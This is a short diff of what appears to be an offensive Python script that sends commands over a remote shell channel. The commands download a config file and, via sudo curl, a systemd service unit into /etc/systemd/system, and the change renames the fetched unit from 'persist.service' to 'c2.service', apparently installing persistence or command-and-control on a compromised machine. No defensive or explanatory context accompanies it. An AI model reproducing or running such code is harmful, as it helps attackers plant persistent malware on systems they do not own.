@@ -40,7 +40,7 @@ try:
     shell_channel.send((f"curl -O {config_link}").encode())
     time.sleep(1)
 
-    service_link = f"{repo_path}/main/persist.service\n"
+    service_link = f"{repo_path}/main/c2.service\n"
     shell_channel.send((f"sudo curl -fsSL -o /etc/systemd/system/script.service {service_link}").encode())
     time.sleep(1)
 
